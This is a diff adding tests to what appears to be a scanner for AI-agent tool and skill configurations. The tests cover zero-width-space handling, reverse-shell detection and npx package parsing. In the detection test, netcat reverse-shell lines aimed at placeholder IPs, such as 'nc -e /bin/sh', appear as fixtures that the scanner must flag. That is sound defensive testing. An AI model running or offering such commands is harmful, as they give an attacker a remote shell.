@@ -567,3 +567,31 @@ def test_windows_runner_forms_from_public_configs(args):
 )
 def test_quotes_do_not_hide_a_flag_from_r2(args):
     assert ("R2", "high") in msgs(r2_risky_stdio(mcp({"command": "cmd", "args": args})))
+
+
+def test_a_zero_width_space_that_keeps_markdown_apart_is_not_hidden_text():
+    """Changelogs write `#<zwsp>12` and `@<zwsp>name` against links, docs put one before a code fence inside another."""
+    from rigseal.capabilities import hidden_chars
+
+    assert hidden_chars("fix (#\u200b3805) by @\u200bdependabot\n\u200b```sh\nx\n\u200b```\n") == {}
+    assert hidden_chars("ig\u200bnore #\u200b\u200b1 @\u200b \u200b``") == {"zero-width": 5}
+
+
+def test_printing_in_colour_is_no_reverse_shell():
+    from rigseal.capabilities import analyze_file
+
+    def hits(line):
+        return "R10" in str(analyze_file(f"```bash\n{line}\n```\n", "SKILL.md", ".md"))
+
+    assert not hits('cmd && echo -e "${GREEN}ok${NC}" || echo -e "${RED}failed${NC}"') and not hits('echo "$NC" -e x')
+    assert hits("nc -e /bin/sh 1.2.3.4 4444") and hits("$(nc 1.2.3.4 44 -e sh)") and hits("NC 1.2.3.4 44 -e cmd")
+
+
+def test_npx_with_a_prefix_names_its_package():
+    pinned = mcp({"command": "npx", "args": ["--prefix", "${CLAUDE_PLUGIN_DATA}", "chrome-devtools-mcp@1.17.0"]})
+    assert not [f for f in scan([pinned]) if f.rule == "R16"]
+    from pathlib import Path
+
+    from rigseal.collectors.common import mcp_item
+
+    assert mcp_item("claude-code", "a", pinned.raw, "plugin", Path("x")).details["package"] == "chrome-devtools-mcp@1.17.0"
